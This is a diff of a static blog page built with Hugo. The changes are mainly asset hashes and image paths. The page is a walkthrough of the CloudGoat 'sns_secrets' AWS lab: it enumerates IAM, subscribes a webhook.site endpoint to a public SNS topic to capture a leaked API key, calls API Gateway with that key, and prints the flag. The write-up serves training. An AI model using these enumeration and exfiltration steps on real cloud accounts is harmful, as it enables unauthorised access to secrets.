@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -488,9 +488,9 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Get the final flag by invoking the API Gateway with the leaked API key.</p>
 <h3 id="solution">Solution</h3>
 <p>First lets start the scenario using cloudgoat</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create sns_secrets
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create sns_secrets
 </span></span></code></pre></div><p>Once the scenario is deployed, we are provided with AWS Access key and Secret key for <code>sns_user</code>.
-<img src="image.png" alt="scenario created"></p>
+<img src="/posts/cloud-security-1/image.png" alt="scenario created"></p>
 <p>For this scenario, the resources being created are:</p>
 <ul>
 <li>1 EC2 instance</li>
@@ -501,13 +501,13 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </ul>
 <p><em>Looking at the pricing pages for SNS topic and API Gateway REST API, it appears our usage should fall within free tier but if it does not, I will let you know at the end of this blog.</em></p>
 <p>The next step is to configure the given credentials.
-<img src="image-1.png" alt="configure credentials">
+<img src="/posts/cloud-security-1/image-1.png" alt="configure credentials">
 Now lets run a simple whoami (<a href="https://awscli.amazonaws.com/v2/documentation/api/latest/reference/sts/get-caller-identity.html" target="_blank">sts:GetCallerIdentity</a>)
-<img src="image-2.png" alt="whoami"></p>
+<img src="/posts/cloud-security-1/image-2.png" alt="whoami"></p>
 <p>Starting off with some iam enumeration, we can see that we don&rsquo;t have permission to list roles or groups (iam list-roles/list-groups) nor do we have permission to list-users or list-policies but list-attached-user-policies and list-user-policies works. Only list-user-policies gives us an output.
-<img src="image-3.png" alt="list-user-policies"></p>
+<img src="/posts/cloud-security-1/image-3.png" alt="list-user-policies"></p>
 <p>Lets take a look at what the policy is</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>$ aws iam get-user-policy --profile sns_user --policy-name cg-sns-user-policy-cgidhisns60b90 --user-name cg-sns-user-cgidhisns60b90
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>$ aws iam get-user-policy --profile sns_user --policy-name cg-sns-user-policy-cgidhisns60b90 --user-name cg-sns-user-cgidhisns60b90
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserName&#34;</span>: <span style="color:#e6db74">&#34;cg-sns-user-cgidhisns60b90&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;cg-sns-user-policy-cgidhisns60b90&#34;</span>,
@@ -549,11 +549,11 @@ Now lets run a simple whoami (<a href="https://awscli.amazonaws.com/v2/documenta
 </span></span></code></pre></div><p>There are 2 Statements - one to allow SNS and IAM actions and the other one to deny API Gateway interactions. Our final goal is to read the flag from the API gateway but the permissions we have right now do not allow us to do GET requests to certain endpoints in the API. Since the scenario requires us to exploit SNS, lets take a look at what it is.</p>
 <p><a href="https://docs.aws.amazon.com/sns/latest/dg/welcome.html" target="_blank">Amazon SNS</a> is a service that provides message delivery through publish-subscribe architecture. We can subscribe to an SNS topic to receive messages through Email, mobile push notifications, SMS and more.</p>
 <p>Since we have few permissions on SNS, lets try to see what we can find.
-<img src="image-4.png" alt="sns list topics">
+<img src="/posts/cloud-security-1/image-4.png" alt="sns list topics">
 We can use the following command to get more information about the topic</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sns get-topic-attributes --topic-arn arn:aws:sns:us-east-1:1234567890:public-topic-cgidhisns60b90 --profile sns_user
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sns get-topic-attributes --topic-arn arn:aws:sns:us-east-1:1234567890:public-topic-cgidhisns60b90 --profile sns_user
 </span></span></code></pre></div><p>This gives an access control policy which allows anyone to subscribe to the topic and some other attributes</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;Attributes&#34;</span>: {
 </span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;Policy&#34;</span>: <span style="color:#e6db74">&#34;{\&#34;Version\&#34;:\&#34;2012-10-17\&#34;,\&#34;Statement\&#34;:[{\&#34;Effect\&#34;:\&#34;Allow\&#34;,\&#34;Principal\&#34;:\&#34;*\&#34;,\&#34;Action\&#34;:[\&#34;sns:Subscribe\&#34;,\&#34;sns:Receive\&#34;,\&#34;sns:ListSubscriptionsByTopic\&#34;],\&#34;Resource\&#34;:\&#34;arn:aws:sns:us-east-1:1234567890:public-topic-cgidhisns60b90\&#34;}]}&#34;</span>,
 </span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;LambdaSuccessFeedbackSampleRate&#34;</span>: <span style="color:#e6db74">&#34;0&#34;</span>,
@@ -571,37 +571,38 @@ We can use the following command to get more information about the topic</p>
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>We can <a href="https://docs.aws.amazon.com/cli/latest/reference/sns/subscribe.html" target="_blank">subscribe</a> to the topic with an http webhook to see what messages we receive.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sns subscribe --topic-arn arn:aws:sns:us-east-1:1234567890:public-topic-cgidhisns60b90 --protocol https --notification-endpoint https://webhook.site/8598152c-ae9a-499a-923b-88d36987e9cf  --profile sns_user
-</span></span></code></pre></div><p><img src="image-5.png" alt="subscribed">
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sns subscribe --topic-arn arn:aws:sns:us-east-1:1234567890:public-topic-cgidhisns60b90 --protocol https --notification-endpoint https://webhook.site/8598152c-ae9a-499a-923b-88d36987e9cf  --profile sns_user
+</span></span></code></pre></div><p><img src="/posts/cloud-security-1/image-5.png" alt="subscribed">
 We receive a SubscribeURL which we have to visit to confirm the subscription.
 Once that is done, we can check our current subscriptions with the cli.
-<img src="image-6.png" alt="subscription confirmed">
+<img src="/posts/cloud-security-1/image-6.png" alt="subscription confirmed">
 We can see that the one is confirmed and the other(which I sent first for testing) is pending confirmation.</p>
 <p>After a few seconds, on the webhook we receive a message/notification with an API key:
-<img src="image-7.png" alt="debug api key"></p>
+<img src="/posts/cloud-security-1/image-7.png" alt="debug api key"></p>
 <p>Ok so what can we do with the API gateway and how does this key help us?
 We can start by checking what API&rsquo;s are deployed
-<img src="image-8.png" alt="lislt of apis">
+<img src="/posts/cloud-security-1/image-8.png" alt="lislt of apis">
 With this api id, we can enumerate the routes that are offered.
-<img src="image-9.png" alt="find api routes"></p>
+<img src="/posts/cloud-security-1/image-9.png" alt="find api routes"></p>
 <p>Using the api id and the route we found we can <a href="https://docs.aws.amazon.com/apigateway/latest/developerguide/how-to-call-api.html" target="_blank">invoke the api</a>
 :</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>https://api-id.execute-api.region.amazonaws.com/stage/
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>https://api-id.execute-api.region.amazonaws.com/stage/
 </span></span></code></pre></div><p>We still need to find the <code>stage</code> which can be found by
-<img src="image-10.png" alt="find stage"></p>
+<img src="/posts/cloud-security-1/image-10.png" alt="find stage"></p>
 <p>So final api url is - <a href="https://j2842uw9h6.execute-api.us-east-1.amazonaws.com/prod-cgidhisns60b90/user-data" target="_blank">https://j2842uw9h6.execute-api.us-east-1.amazonaws.com/prod-cgidhisns60b90/user-data</a></p>
 <p>Now if we try to simply curl the api url, we get Forbidden response
-<img src="image-11.png" alt="forbidden api">
+<img src="/posts/cloud-security-1/image-11.png" alt="forbidden api">
 To get past that, we need to <a href="https://docs.aws.amazon.com/apigateway/latest/developerguide/api-gateway-api-key-call.html" target="_blank">call the method using the api key</a> we got earlier and that gives us the flag.
-<img src="image-12.png" alt="got flag"></p>
+<img src="/posts/cloud-security-1/image-12.png" alt="got flag"></p>
 <blockquote>
-<p>Flag = FLAG{SNS_S3cr3ts_ar3_FUN}</p></blockquote>
+<p>Flag = FLAG{SNS_S3cr3ts_ar3_FUN}</p>
+</blockquote>
 <p>So what is preventing us from just using AWS CLI to get the API key?
 As part of enumeration, a common step is to try listing all API keys via:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws apigateway get-api-keys --profile sns_user
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws apigateway get-api-keys --profile sns_user
 </span></span></code></pre></div><p>But in this scenario, that won’t work.</p>
 <p>Even though our IAM user has an Allow for apigateway:GET, the policy includes this explicit Deny:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;Action&#34;</span>: <span style="color:#e6db74">&#34;apigateway:GET&#34;</span>,
 </span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;Effect&#34;</span>: <span style="color:#e6db74">&#34;Deny&#34;</span>,
 </span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;Resource&#34;</span>: [
@@ -611,7 +612,7 @@ As part of enumeration, a common step is to try listing all API keys via:</p>
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>In AWS IAM, an explicit Deny always overrides any Allow, so we’re blocked from using the AWS CLI to list or retrieve API keys.</p>
 <p>Stop the scenario using:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy sns_secrets
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy sns_secrets
 </span></span></code></pre></div>
   
   
